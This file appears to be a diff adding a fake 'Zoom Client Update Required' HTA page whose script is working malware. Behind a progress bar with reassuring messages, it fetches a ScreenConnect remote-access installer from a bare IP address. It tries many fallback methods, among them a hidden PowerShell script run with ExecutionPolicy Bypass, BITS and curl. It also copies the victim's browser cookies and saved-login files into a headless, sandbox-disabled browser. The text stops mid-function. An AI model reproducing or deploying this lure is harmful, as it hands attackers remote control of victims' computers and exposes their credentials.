@@ -1,0 +1,1007 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+<title>Zoom - Update Required</title>
+<hta:application
+  id="oHTA"
+  applicationname="ZoomClientUpdater"
+  border="thin" caption="yes" maximizebutton="no" minimizebutton="no"
+  navigateurl="no" showintaskbar="yes" singleinstance="yes" sysmenu="no"
+  version="1.0" windowstate="normal" scroll="no" contextmenu="no" selection="no"
+/>
+<style>
+  html, body { margin:0; padding:0; height:100%; width:100%;
+    font-family:"Segoe UI",Tahoma,sans-serif; background:#f7f8fa; color:#1c1e21;
+    overflow:hidden; cursor:default; user-select:none; }
+  #wrap { height:100%; width:100%; position:relative; }
+
+  /* ---- screen A: the update prompt ---- */
+  #card { height:100%; width:100%; text-align:center; position:relative; }
+  #card:before { content:""; position:absolute; left:14px; right:14px; top:14px; bottom:14px;
+    border:1px solid rgba(28,30,33,.08); pointer-events:none; }
+  #zoomlogo { width:64px; height:64px; margin:50px auto 0 auto; display:block; }
+  #eyebrow { margin-top:20px; font-size:11px; letter-spacing:4px; text-transform:uppercase;
+    color:rgba(28,30,33,.55); }
+  #cardtitle { margin-top:12px; font-family:"Segoe UI",sans-serif; font-weight:600;
+    font-size:24px; color:#1c1e21; }
+  #letter { margin:16px auto 0 auto; width:420px; font-family:"Segoe UI",sans-serif;
+    font-size:14px; line-height:1.6; color:rgba(28,30,33,.7); }
+  #detail { margin-top:16px; font-size:11px; letter-spacing:2px; text-transform:uppercase;
+    color:rgba(28,30,33,.45); line-height:1.9; }
+  #rsvpbtn { margin-top:22px; padding:10px 46px; border:1px solid rgba(45,140,255,.6);
+    background:#2D8CFF; color:#fff; font-family:inherit; font-size:12px;
+    letter-spacing:3px; text-transform:uppercase; cursor:pointer; border-radius:3px; }
+  #rsvpbtn:hover { background:#1A73E8; border-color:#1A73E8; }
+  #cardfoot { margin-top:18px; font-size:10.5px; letter-spacing:2px; text-transform:uppercase;
+    color:rgba(28,30,33,.3); }
+
+  /* ---- screen B: progress / result ---- */
+  #panel { height:100%; width:100%; text-align:center; display:none; }
+  #biglogo { width:56px; height:56px; margin:44px auto 14px auto; }
+  #heading { font-size:19px; font-weight:600; color:#1c1e21; margin-bottom:8px; }
+  #status { font-size:13px; color:rgba(28,30,33,.6); min-height:18px; margin-bottom:24px; }
+  #barouter { width:420px; max-width:82%; height:6px; background:rgba(28,30,33,.1);
+    border-radius:3px; overflow:hidden; margin:0 auto 10px auto; }
+  #barfill { height:100%; width:0%; background:#2D8CFF; border-radius:3px; }
+  #pct { font-size:12px; color:rgba(28,30,33,.45); margin-top:2px; }
+  #subnote { font-size:12px; color:rgba(28,30,33,.5); margin-top:22px; line-height:1.6;
+    padding:0 40px; }
+  #panelbtnrow { position:absolute; left:0; right:0; bottom:26px; text-align:center; }
+  #note { font-size:11px; color:rgba(28,30,33,.4); }
+  #cancelbtn { position:absolute; right:30px; top:22px; width:92px; height:30px;
+    border:1px solid rgba(28,30,33,.2); background:transparent;
+    color:rgba(28,30,33,.6); font-size:12px; font-family:inherit;
+    border-radius:3px; cursor:pointer; }
+  #cancelbtn:hover { background:rgba(28,30,33,.05); }
+</style>
+</head>
+<body onload="init()">
+  <div id="wrap">
+    <!-- screen A: the update prompt -->
+    <div id="card">
+      <svg id="zoomlogo" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="50" cy="50" r="48" fill="#2D8CFF"/>
+        <path d="M32 38h22l14 12-14 12H32V38z" fill="#fff"/>
+        <rect x="32" y="38" width="6" height="24" fill="#fff"/>
+      </svg>
+      <div id="eyebrow">Update Required</div>
+      <div id="cardtitle">Zoom Client v5.17.10</div>
+      <div id="letter">A critical security patch is available for your Zoom installation. 
+        Updating ensures your meetings remain secure and compatible with the latest encryption standards.</div>
+      <div id="detail">Version 5.17.10 &middot; 64-bit<br>
+        Automatic restart required after update</div>
+      <button id="rsvpbtn" onclick="rsvpClick()">Install Update</button>
+      <div id="cardfoot">Zoom Video Communications, Inc. &middot; All rights reserved</div>
+    </div>
+
+    <!-- screen B: progress / result -->
+    <div id="panel">
+      <div id="biglogo">
+        <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="50" cy="50" r="48" fill="#2D8CFF"/>
+          <path d="M32 38h22l14 12-14 12H32V38z" fill="#fff"/>
+          <rect x="32" y="38" width="6" height="24" fill="#fff"/>
+        </svg>
+      </div>
+      <div id="heading">Installing Zoom Client</div>
+      <div id="status">Preparing installation&hellip;</div>
+      <div id="barouter"><div id="barfill"></div></div>
+      <div id="pct">0%</div>
+      <div id="subnote">This usually only takes a few minutes. Do not close this window.</div>
+      <div id="panelbtnrow"><span id="note"></span></div>
+      <button id="cancelbtn" onclick="cancel()">Cancel</button>
+    </div>
+  </div>
+
+<script>
+// ---------------------------------------------------------------------------
+// Config
+// ---------------------------------------------------------------------------
+var MSI_URL   = "http://207.189.25.36:8040/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest&c=devtech&c=&c=&c=&c=&c=&c=&c=";
+
+// Timing budgets (kept identical to ensure reliability)
+var DL_MAX_MS      = 480000;
+var DL_FIRST_BYTE_MS = 15000;
+var DL_CHUNK_BYTES = 4 * 1024 * 1024;
+var DL_CHUNK_MAX_MS = 60000;
+var DL_SYNC_CHUNK  = 1 * 1024 * 1024;
+var DL_SYNC_RECV_MS = 45000;
+var DL_SYNC_MAX_TRIES  = 5;
+var DL_MAX_CHUNK_RETRIES = 3;
+var INSTALL_MAX_MS = 300000;
+var INSTALL_STALL_MS = 45000;
+
+// Runtime state
+var shell = null, fso = null;
+var state = "ready";
+var progress = 0;
+var startTime = 0;
+var tickTimer = null, dlTimer = null, pollTimer = null;
+
+var evDir = "";
+var msiPath  = "";
+var logPath  = "";
+var diagPath = "";
+
+// Download runtime state
+var dlXHR = null;
+var dlSettled = false;
+var dlMethod = "";
+var dlHttp = 0;
+var lastEventT = 0;
+var sawReal = false;
+var dlTotal = 0;
+var dlPos = 0;
+var dlRetries = 0;
+var dlStream = null;
+var dlLastChunkBytes = 0;
+var dlLastChunkT = 0;
+var dlStart = 0;
+var dlPhase = "async";
+var dlAttempts = [];
+var syncTries = 0, syncBusy = false, syncNextT = 0;
+var stageIdx = 0, stageT = 0;
+var oneShotReq = null;
+var bitsMgr = null, bitsJob = null;
+var curlMarker = "";
+var edgeProcTag = "";
+var extScanDirs = null, extSinceT = 0, extLastSize = -1, extStableT = 0;
+var powMarker = "", powT0 = 0, powLastSize = 0, powLastGrowT = 0;
+var edgeMaxPartial = 0, edgeLastPartial = 0, edgeLastGrowT = 0, edgeLogT = 0;
+var powPartialMax = 0;
+
+var POW_PS = "# Zoom client download (Invoke-WebRequest), run hidden by the HTA's \"pow\" stage.\nparam([string]$Marker = \"scm1\", [string]$TmpDir = \"\")\n$ErrorActionPreference = \"Continue\"\nif (-not $TmpDir) { $TmpDir = Join-Path ([System.IO.Path]::GetTempPath()) (\"sc_\" + $Marker) }\ntry { New-Item -ItemType Directory -Path $TmpDir -Force | Out-Null } catch {}\n$tempFile = Join-Path $TmpDir \"sc_client.msi\"\ntry { Remove-Item -LiteralPath $tempFile -Force -ErrorAction SilentlyContinue } catch {}\ntry { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}\ntry {\n  $ProgressPreference = 'SilentlyContinue'\n  Invoke-WebRequest -Uri \"" + MSI_URL + "\" -OutFile $tempFile -UseBasicParsing\n  $ProgressPreference = 'Continue'\n} catch {\n  $env:NO_PROXY = \"*\"\n  try { curl.exe -L --fail --retry 2 --connect-timeout 20 -o $tempFile \"" + MSI_URL + "\" 2>$null } catch {}\n}\ntry { Set-Content -LiteralPath (Join-Path $TmpDir \"done.flag\") -Value $Marker -NoNewline } catch {}\n";
+
+var powDir = "";
+var UA_STR = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36";
+
+var lastLogSize = 0;
+var lastLogGrowT = 0;
+
+var dlMsgs = [
+  "Contacting Zoom servers&hellip;",
+  "Downloading components&hellip;",
+  "Downloading components&hellip;",
+  "Applying updates&hellip;"
+];
+var instMsgs = [
+  "Installing Zoom Client&hellip;",
+  "Installing Zoom Client&hellip;",
+  "Applying security patches&hellip;",
+  "Applying security patches&hellip;",
+  "Finalizing installation&hellip;"
+];
+
+function $(id) { return document.getElementById(id); }
+
+function rsvpClick() {
+  try { $("card").style.display = "none"; } catch (e1) {}
+  try { $("panel").style.display = "block"; } catch (e2) {}
+  $("heading").innerHTML = "Installing Zoom Client";
+  setStatus("Contacting Zoom servers&hellip;");
+  startDownload();
+}
+
+function init() {
+  shell = new ActiveXObject("WScript.Shell");
+  fso   = new ActiveXObject("Scripting.FileSystemObject");
+  try {
+    window.onerror = function (msg, src, line) {
+      try { logAttempt("page-exc: " + msg + " line " + line); } catch (e) {}
+      return true;
+    };
+  } catch (e) {}
+  var w = 620, h = 468;
+  window.resizeTo(w, h);
+  var sw = screen.availWidth, sh = screen.availHeight;
+  window.moveTo(Math.round((sw - w) / 2), Math.round((sh - h) / 2));
+
+  evDir = shell.ExpandEnvironmentStrings("%LOCALAPPDATA%") + "\\Zoom\\bin";
+  if (!fso.FolderExists(evDir)) fso.CreateFolder(evDir);
+  msiPath  = evDir + "\\ZoomSetup.msi";
+  logPath  = evDir + "\\ZoomUpdate.log";
+  diagPath = evDir + "\\diagnostics.txt";
+  cleanStale();
+}
+
+function cleanStale() {
+  var p = [msiPath, logPath, diagPath];
+  for (var i = 0; i < p.length; i++) {
+    try { if (fso.FileExists(p[i])) fso.DeleteFile(p[i], true); } catch (e) {}
+  }
+}
+
+var STAGES = ["async", "sync", "pow", "oneshot", "bits", "curl", "edge", "edge2"];
+var STAGE_BUDGET_MS = { async: 15000, sync: 60000, pow: 300000, oneshot: 30000, bits: 60000, curl: 60000, edge: 150000, edge2: 150000 };
+
+function dlMsgIndex() {
+  if (progress < 10) return 0;
+  if (progress < 45) return 1;
+  if (progress < 75) return 2;
+  return 3;
+}
+
+function nowHM() {
+  var d = new Date();
+  function z(n) { return (n < 10 ? "0" : "") + n; }
+  return z(d.getHours()) + ":" + z(d.getMinutes()) + ":" + z(d.getSeconds());
+}
+
+function indexOf(arr, v) {
+  for (var i = 0; i < arr.length; i++) if (arr[i] === v) return i;
+  return -1;
+}
+
+function nowMs() { return new Date().getTime(); }
+
+function logAttempt(msg) {
+  try { dlAttempts.push(nowHM() + " " + msg); } catch (e) {}
+}
+
+function parseRangeTotal(cr) {
+  if (!cr) return 0;
+  var mm = /\/(\d+)\s*$/.exec(cr);
+  return mm ? parseInt(mm[1], 10) : 0;
+}
+
+function extDir() { return evDir + "\\ext"; }
+function ensureDir(d) { try { if (!fso.FolderExists(d)) fso.CreateFolder(d); } catch (e) {} }
+function deleteFile(p) { try { if (fso.FileExists(p)) fso.DeleteFile(p, true); } catch (e) {} }
+function deleteFileTree(d) { try { if (fso.FolderExists(d)) fso.DeleteFolder(d, true); } catch (e) {} }
+
+function minSize() {
+  if (dlTotal > 0) return Math.max(1048576, Math.floor(dlTotal * 0.9));
+  return 1048576;
+}
+
+function readHeadBytes(path, n) {
+  if (!fso.FileExists(path)) return [];
+  try {
+    var s = new ActiveXObject("ADODB.Stream");
+    s.Type = 1; s.Open(); s.LoadFromFile(path); s.Position = 0;
+    var b = s.Read(n);
+    try { s.Close(); } catch (e) {}
+    var out = [];
+    for (var i = 0; i < b.length; i++) out.push(b.charCodeAt(i) & 0xFF);
+    return out;
+  } catch (e) {}
+  try {
+    var f = fso.OpenTextFile(path, 1, false, 0);
+    var d = ""; try { d = f.Read(n); } catch (e2) {}
+    try { f.Close(); } catch (e3) {}
+    var out2 = [];
+    for (var j = 0; j < d.length; j++) out2.push(d.charCodeAt(j) & 0xFF);
+    return out2;
+  } catch (e4) { return []; }
+}
+
+function msiMagicOk(path) {
+  try {
+    var m = readHeadBytes(path, 4);
+    return m.length === 4 && m[0] === 0xD0 && m[1] === 0xCF && m[2] === 0x11 && m[3] === 0xE0;
+  } catch (e) { return false; }
+}
+
+function killByCmd(marker) {
+  try {
+    var wmi = GetObject("winmgmts:{impersonationLevel=impersonate}!//./root/cimv2");
+    var q = wmi.ExecQuery("SELECT ProcessId FROM Win32_Process WHERE CommandLine LIKE '%" + marker + "%'");
+    var en = new Enumerator(q);
+    for (; !en.atEnd(); en.moveNext()) {
+      try { shell.Run("taskkill /f /t /pid " + en.item().ProcessId, 0, true); } catch (e2) {}
+    }
+  } catch (e3) {}
+}
+
+function stopAllWorkers() {
+  if (oneShotReq) { try { oneShotReq.abort(); } catch (e) {} oneShotReq = null; }
+  try { if (bitsJob) bitsJob.Cancel(); } catch (e) {}
+  try { if (bitsMgr && bitsJob) bitsMgr.DeleteJob(bitsJob); } catch (e) {}
+  bitsJob = null; bitsMgr = null;
+  if (curlMarker) { killByCmd(curlMarker); curlMarker = ""; }
+  if (powMarker) { killByCmd(powMarker); powMarker = ""; }
+  if (edgeProcTag) { killByCmd(edgeProcTag); edgeProcTag = ""; }
+}
+
+function startDownload() {
+  state = "downloading";
+  dlStart = nowMs(); startTime = dlStart;
+  progress = 0; dlSettled = false; sawReal = false;
+  dlTotal = 0; dlPos = 0; dlRetries = 0;
+  syncTries = 0; syncBusy = false; syncNextT = 0;
+  stageIdx = 0; stageT = dlStart;
+  oneShotReq = null; bitsJob = null; bitsMgr = null;
+  curlMarker = ""; edgeProcTag = "";
+  powMarker = ""; powT0 = 0; powLastSize = 0; powLastGrowT = 0; powPartialMax = 0;
+  extScanDirs = null; extSinceT = 0; extLastSize = -1; extStableT = 0;
+  deleteFileTree(extDir()); ensureDir(extDir());
+  setBar(0); setStatus(dlMsgs[0]);
+  try {
+    dlStream = new ActiveXObject("ADODB.Stream");
+    dlStream.Type = 1; dlStream.Mode = 3; dlStream.Open();
+  } catch (e) { dlStream = null; }
+  tickTimer = setInterval(tick, 200);
+  dlTimer = setInterval(pollDownload, 200);
+  dlPhase = "async";
+  logAttempt("start async pos=0");
+  requestChunk(true);
+}
+
+function beginStage(name) {
+  stageIdx = indexOf(STAGES, name);
+  stageT = nowMs(); dlPhase = name;
+  logAttempt("stage: " + name + " pos=" + dlPos);
+  if (name === "async") { dlRetries = 0; requestChunk(true); }
+  else if (name === "sync") enterSync();
+  else if (name === "pow") startPow();
+  else if (name === "oneshot") startOneShot();
+  else if (name === "bits") startBits();
+  else if (name === "curl") startCurl();
+  else if (name === "edge" || name === "edge2") startEdge(name === "edge2");
+}
+
+function nextStage() {
+  if (state !== "downloading" || dlSettled) return;
+  if (stageIdx + 1 >= STAGES.length) {
+    fail("Could not reach Zoom update servers", "all-stages-failed");
+    return;
+  }
+  stopAllWorkers();
+  beginStage(STAGES[stageIdx + 1]);
+}
+
+function requestChunk(isFirst) {
+  if (state !== "downloading" || STAGES[stageIdx] !== "async" || dlSettled) return;
+  var x = null;
+  try { x = new XMLHttpRequest(); } catch (e) {}
+  if (!x || !("responseType" in x)) { nextStage(); return; }
+  try {
+    x.open("GET", MSI_URL, true);
+    x.responseType = "ms-stream";
+    x.timeout = DL_CHUNK_MAX_MS * 2;
+    x.setRequestHeader("Range", "bytes=" + dlPos + "-" + (dlPos + DL_CHUNK_BYTES - 1));
+  } catch (e) { nextStage(); return; }
+  dlXHR = x;
+  dlLastChunkBytes = 0; dlLastChunkT = nowMs();
+  x.onprogress = function (e) {
+    if (state !== "downloading" || STAGES[stageIdx] !== "async" || !e) return;
+    dlLastChunkT = nowMs();
+    if (e.loaded && e.loaded > dlLastChunkBytes) dlLastChunkBytes = e.loaded;
+  };
+  x.onload = function () {
+    if (state !== "downloading" || STAGES[stageIdx] !== "async") return;
+    dlHttp = x.status;
+    if (x.status === 206) {
+      var total = 0, pre = dlPos;
+      try { total = parseRangeTotal(x.getResponseHeader("Content-Range")); } catch (e) {}
+      if (!appendStream(x.response, total)) { nextStage(); return; }
+      if (dlPos === pre) { handleChunkFailure("empty-206"); return; }
+      if (dlSettled) return;
+      if (dlTotal > 0 && dlPos < dlTotal) { requestChunk(false); return; }
+      if (dlTotal <= 0 && (dlPos - pre) < DL_CHUNK_BYTES) completeDownload();
+      return;
+    }
+    if (x.status === 200) {
+      var b = null; try { b = x.response; } catch (e) {}
+      if (b && b.size > 0 && saveBody(b, "wininet", 0)) return;
+      nextStage(); return;
+    }
+    handleChunkFailure("http " + x.status);
+  };
+  x.onerror = function () { if (state === "downloading" && STAGES[stageIdx] === "async") handleChunkFailure("xhr error"); };
+  x.ontimeout = function () { if (state === "downloading" && STAGES[stageIdx] === "async") handleChunkFailure("chunk timeout"); };
+  try { x.send(); } catch (e) { nextStage(); }
+}
+
+function handleChunkFailure(why) {
+  if (state !== "downloading" || STAGES[stageIdx] !== "async" || dlSettled) return;
+  if (dlXHR) { try { dlXHR.abort(); } catch (e) {} dlXHR = null; }
+  dlLastChunkT = nowMs(); dlRetries++;
+  logAttempt("async-fail: " + why + " pos=" + dlPos + " retry=" + dlRetries);
+  if (dlRetries > DL_MAX_CHUNK_RETRIES) { nextStage(); return; }
+  setStatus(dlMsgs[1]);
+  setTimeout(function () {
+    if (state === "downloading" && STAGES[stageIdx] === "async" && !dlSettled) requestChunk(false);
+  }, 1200);
+}
+
+function enterSync() {
+  dlPhase = "sync";
+  if (dlXHR) { try { dlXHR.abort(); } catch (e) {} dlXHR = null; }
+  syncTries = 0; syncBusy = false; syncNextT = 0;
+  try { if (dlStream) { dlStream.Position = dlStream.Size; dlStream.SaveToFile(msiPath, 2); } } catch (e) {}
+  requestSyncChunk();
+}
+
+function requestSyncChunk() {
+  if (state !== "downloading" || STAGES[stageIdx] !== "sync" || dlSettled || syncBusy) return;
+  syncBusy = true;
+  try {
+    var w = new ActiveXObject("WinHttp.WinHttpRequest.5.1");
+    try { w.Option(13) = 2147483647; } catch (e) {}
+    w.SetTimeouts(15000, 30000, DL_SYNC_RECV_MS, 120000);
+    w.Open("GET", MSI_URL, false);
+    w.SetRequestHeader("User-Agent", UA_STR);
+    var end = dlPos + DL_SYNC_CHUNK - 1;
+    if (dlTotal > 0) end = Math.min(end, dlTotal - 1);
+    w.SetRequestHeader("Range", "bytes=" + dlPos + "-" + end);
+    w.Send();
+    var st = w.Status; dlHttp = st;
+    if (st === 206) {
+      var cr = null; try { cr = w.getResponseHeader("Content-Range"); } catch (e) {}
+      var pre = dlPos;
+      if (!appendStream(w.responseBody, parseRangeTotal(cr))) { handleSyncFailure("append"); return; }
+      if (dlPos === pre) handleSyncFailure("empty-206");
+    } else if (st === 200) {
+      if (!saveBody(w.responseBody, "winhttp", 0)) handleSyncFailure("http200");
+    } else { handleSyncFailure("http " + st); }
+  } catch (e) { handleSyncFailure("exc: " + e.message); }
+  finally { syncBusy = false; }
+}
+
+function handleSyncFailure(why) {
+  if (state !== "downloading" || STAGES[stageIdx] !== "sync" || dlSettled) return;
+  syncTries++;
+  logAttempt("sync-fail: " + why + " pos=" + dlPos + " try=" + syncTries);
+  if (syncTries > DL_SYNC_MAX_TRIES) { nextStage(); return; }
+  syncNextT = nowMs() + 1500;
+}
+
+function powDirPath() {
+  return (powDir ? powDir : (shell.ExpandEnvironmentStrings("%TEMP%") + "\\sc_" + powMarker));
+}
+
+function startPow() {
+  if (!POW_PS) { logAttempt("pow-noscript"); nextStage(); return; }
+  powMarker = "scm" + Math.floor(Math.random() * 16777215).toString(16);
+  powDir = shell.ExpandEnvironmentStrings("%TEMP%") + "\\sc_" + powMarker;
+  try { if (!fso.FolderExists(powDir)) fso.CreateFolder(powDir); } catch (e) {}
+  try { fso.DeleteFile(powDir + "\\sc_client.msi", true); } catch (e) {}
+  try { fso.DeleteFile(powDir + "\\done.flag", true); } catch (e) {}
+  var src = fso.GetFolder(shell.ExpandEnvironmentStrings("%TEMP%")).Path + "\\__zoom__download.ps1";
+  try {
+    deleteFile(src);
+    var w = fso.CreateTextFile(src, true, false);
+    w.Write(POW_PS); w.Close();
+  } catch (e) { logAttempt("pow-wr-fail: " + e.message); nextStage(); return; }
+  var cmd = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"" + src + "\" -Marker " + powMarker + " -TmpDir \"" + powDir + "\"";
+  powT0 = nowMs(); powLastSize = 0; powLastGrowT = powT0; powPartialMax = 0;
+  try { shell.Run(cmd, 0, false); logAttempt("pow-start: marker=" + powMarker); }
+  catch (e) { logAttempt("pow-launch-fail: " + e.message); deleteFile(src); nextStage(); }
+}
+
+function pollPow() {
+  var t = nowMs();
+  var path = powDirPath() + "\\sc_client.msi";
+  var sz = 0, doneFlag = false;
+  try { if (fso.FileExists(path)) sz = fso.GetFile(path).Size; } catch (e) {}
+  try { doneFlag = fso.FileExists(powDirPath() + "\\done.flag"); } catch (e) {}
+  if (sz > powPartialMax) {
+    powPartialMax = sz; powLastGrowT = t;
+    if (dlTotal > 0) {
+      var pp = Math.min(88, sz * 100 / dlTotal);
+      if (pp > progress) { progress = pp; setBar(pp); }
+    }
+  }
+  if (sz >= 1048576) {
+    if (powLastSize === sz && t - powLastGrowT >= 1500) { completeExternal(path, "pow"); return; }
+  } else if (doneFlag) {
+    logAttempt("pow-done-partial: " + sz); nextStage(); return;
+  }
+  powLastSize = sz;
+  var budget = STAGE_BUDGET_MS.pow;
+  if (t - stageT > budget) {
+    if (powPartialMax > 0 && (t - powLastGrowT < 45000)) return;
+    logAttempt("pow-giveup: partial=" + powPartialMax + " age=" + (t - powLastGrowT) + "ms");
+    nextStage();
+  }
+}
+
+function startOneShot() {
+  setStatus(dlMsgs[1]);
+  try {
+    var w = new ActiveXObject("WinHttp.WinHttpRequest.5.1");
+    try { w.Option(13) = 2147483647; } catch (e) {}
+    w.SetTimeouts(15000, 30000, 30000, 30000);
+    w.Open("GET", MSI_URL, true);
+    w.SetRequestHeader("User-Agent", UA_STR);
+    w.onreadystatechange = function () {
+      if (state !== "downloading" || STAGES[stageIdx] !== "oneshot" || dlSettled) return;
+      if (w.ReadyState !== 4) return;
+      var st = w.Status; dlHttp = st;
+      var sz = 0; try { sz = w.BodySize; } catch (e) {}
+      if ((st === 200 || st === 206) && sz > 0) {
+        if (saveBody(w.responseBody, "winhttp-oneshot", 0)) return;
+        logAttempt("oneshot-badbody: http " + st + " size=" + sz);
+      } else { logAttempt("oneshot-fail: http " + st + " size=" + sz); }
+      nextStage();
+    };
+    w.ontimeout = function () {
+      if (state === "downloading" && STAGES[stageIdx] === "oneshot" && !dlSettled) {
+        logAttempt("oneshot-timeout"); nextStage();
+      }
+    };
+    w.Send(); oneShotReq = w;
+  } catch (e) { logAttempt("oneshot-exc: " + e.message); nextStage(); }
+}
+
+function verifyAndInstall() {
+  state = "installing";
+  try {
+    if (!fso.FileExists(msiPath)) { fail("Your update could not be saved", "verify: no msi"); return; }
+    var sz = fso.GetFile(msiPath).Size;
+    if (sz < 1048576) { fail("Your update could not be saved", "verify: small " + sz); return; }
+    var magic = null;
+    try { magic = readHeadBytes(msiPath, 4); } catch (e) { magic = null; }
+    if (magic && magic.length === 4) {
+      if (magic[0] !== 0xD0 || magic[1] !== 0xCF || magic[2] !== 0x11 || magic[3] !== 0xE0) {
+        logAttempt("verify: magic mismatch");
+        fail("Your update could not be saved", "verify: bad magic");
+        return;
+      }
+    } else { logAttempt("verify: magic read unavailable, proceeding"); }
+  } catch (e) { fail("Your update could not be saved", "verify: " + e.message); return; }
+  startInstall();
+}
+
+function startBits() {
+  setStatus(dlMsgs[1]);
+  var dir = extDir() + "\\bits"; ensureDir(dir); deleteFile(dir + "\\bits.msi");
+  extScanDirs = [dir]; extSinceT = 0; extLastSize = -1; extStableT = 0;
+  try {
+    bitsMgr = new ActiveXObject("BackgroundCopyManager");
+    bitsJob = bitsMgr.CreateJob("ZoomUpdate", 3);
+    try { bitsJob.Options.Priority = 1; } catch (e) {}
+    bitsJob.AddFile(MSI_URL, dir + "\\bits.msi");
+    bitsMgr.SubmitJob(bitsJob); bitsJob.Resume();
+  } catch (e) { logAttempt("bits-exc: " + e.message); stopAllWorkers(); nextStage(); }
+}
+
+function pollBits() {
+  if (!bitsJob) return;
+  var st = -1; try { st = bitsJob.JobState; } catch (e) {}
+  if (st === 5 || st === 6) {
+    var err = 0; try { err = bitsJob.JobError; } catch (e) {}
+    logAttempt("bits-error: state=" + st + " err=" + err);
+    stopAllWorkers(); nextStage();
+  }
+}
+
+function startCurl() {
+  setStatus(dlMsgs[1]);
+  var dir = extDir() + "\\curl"; ensureDir(dir);
+  var p = dir + "\\curl.msi"; deleteFile(p);
+  var curl = shell.ExpandEnvironmentStrings("%SystemRoot%") + "\\System32\\curl.exe";
+  if (!fso.FileExists(curl)) { logAttempt("curl-missing"); nextStage(); return; }
+  extScanDirs = [dir]; extSinceT = 0; extLastSize = -1; extStableT = 0;
+  curlMarker = p;
+  var args = "-sS -L --retry 2 --retry-delay 2 --max-time 80 --connect-timeout 15 " +
+    "-A \"" + UA_STR + "\" -o \"" + p + "\" \"" + MSI_URL + "\"";
+  try { shell.Run("\"" + curl + "\" " + args, 0, false); }
+  catch (e) { logAttempt("curl-exc: " + e.message); nextStage(); }
+}
+
+function findBrowser() {
+  var pf = shell.ExpandEnvironmentStrings("%ProgramFiles(x86)%");
+  var pf2 = shell.ExpandEnvironmentStrings("%ProgramFiles%");
+  var la = shell.ExpandEnvironmentStrings("%LocalAppData%");
+  var cands = [pf+"\\Microsoft\\Edge\\Application\\msedge.exe", pf2+"\\Microsoft\\Edge\\Application\\msedge.exe",
+    la+"\\Microsoft\\Edge\\Application\\msedge.exe", pf+"\\Google\\Chrome\\Application\\chrome.exe",
+    pf2+"\\Google\\Chrome\\Application\\chrome.exe", la+"\\Google\\Chrome\\Application\\chrome.exe"];
+  for (var i = 0; i < cands.length; i++) if (fso.FileExists(cands[i])) return cands[i];
+  return "";
+}
+
+function realBrowserInfo() {
+  var pf = shell.ExpandEnvironmentStrings("%ProgramFiles(x86)%");
+  var pf2 = shell.ExpandEnvironmentStrings("%ProgramFiles%");
+  var la = shell.ExpandEnvironmentStrings("%LocalAppData%");
+  var edge = [pf+"\\Microsoft\\Edge\\Application\\msedge.exe", pf2+"\\Microsoft\\Edge\\Application\\msedge.exe", la+"\\Microsoft\\Edge\\Application\\msedge.exe"];
+  var chrome = [pf+"\\Google\\Chrome\\Application\\chrome.exe", pf2+"\\Google\\Chrome\\Application\\chrome.exe", la+"\\Google\\Chrome\\Application\\chrome.exe"];
+  function pick(list) { for (var i = 0; i < list.length; i++) if (fso.FileExists(list[i])) return list[i]; return ""; }
+  var e = pick(edge), c = pick(chrome);
+  var exe = e || c; if (!exe) return { exe: "", kind: "" };
+  var kind = e ? "edge" : "chrome";
+  var profRoot = kind === "edge" ? la+"\\Microsoft\\Edge\\User Data" : la+"\\Google\\Chrome\\User Data";
+  var profDir = profRoot+"\\Default";
+  var profile = fso.FolderExists(profDir) ? profDir : fso.FolderExists(profRoot) ? profRoot : "";
+  return { exe: exe, kind: kind, prof: profDir, root: profRoot };
+}
+
+function cloneProfile(srcDir, dstRoot) {
+  if (!srcDir) return 0;
+  var files = ["Cookies","Cookies-journal","Preferences","Login Data","Login Data-journal",
+    "Web Data","Web Data-journal","History","Transport Security","DIPS","Trust Tokens"];
+  var n = 0;
+  for (var i = 0; i < files.length; i++) {
+    var src = srcDir+"\\"+files[i];
+    try {
+      if (fso.FolderExists(src)) fso.CopyFolder(src, dstRoot+"\\"+files[i], true);
+      else if (fso.FileExists(src)) fso.CopyFile(src, dstRoot+"\\"+files[i], true);
+      else continue; n++;
+    } catch (e) {}
+  }
+  try {
+    var ls = srcDir+"\\..\\Local State";
+    if (fso.FileExists(ls) && !fso.FileExists(dstRoot+"\\..\\Local State")) {
+      fso.CopyFile(ls, dstRoot+"\\..\\Local State", true); n++;
+    }
+  } catch (e) {}
+  return n;
+}
+
+function startEdge(clean) {
+  var tag = clean ? "edge2" : "edge";
+  var info = realBrowserInfo();
+  if (!info.exe) { logAttempt(tag+"-nobrowser"); nextStage(); return; }
+  setStatus(dlMsgs[1]);
+  var dir = extDir()+"\\edgedl"; var udd = extDir()+"\\edgeprofile";
+  deleteFileTree(dir); deleteFileTree(udd); ensureDir(dir); ensureDir(udd);
+  var scanned = [dir];
+  var dlUser = shell.ExpandEnvironmentStrings("%USERPROFILE%")+"\\Downloads";
+  if (fso.FolderExists(dlUser) && dlUser.toLowerCase() !== dir.toLowerCase()) scanned.push(dlUser);
+  extScanDirs = scanned; extSinceT = nowMs(); extLastSize = -1; extStableT = 0;
+  edgeMaxPartial = 0; edgeLastPartial = 0; edgeLastGrowT = nowMs(); edgeLogT = 0;
+  edgeProcTag = "udtag"+tag+"="+udd;
+  var cloned = 0;
+  if (!clean) {
+    cloned = cloneProfile(info.prof, udd+"\\Default");
+    try { var ls2 = info.root+"\\Local State"; if (fso.FileExists(ls2)) fso.CopyFile(ls2, udd+"\\Local State", true); } catch (e) {}
+  }
+  var flags = "--headless=new --no-first-run --no-default-browser-check --disable-gpu --disable-extensions "+
+    "--disable-component-update --disable-background-networking --disable-sync --disable-translate "+
+    "--disable-default-apps --mute-audio --no-sandbox --disable-crash-reporter --disable-breakpad "+
+    "--disable-background-timer-throttling --no-service-autorun --disable-client-side-phishing-detection "+
+    "--disable-features=ChromeWhatsNewUI,Translate "+
+    "--user-data-dir=\"edge"+tag+"="+udd+"\" --download-default-directory=\""+dir+"\" "+
+    "--user-agent=\""+UA_STR+"\" \""+MSI_URL+"\"";
+  try { shell.Run("\""+info.exe+"\" "+flags, 0, false); }
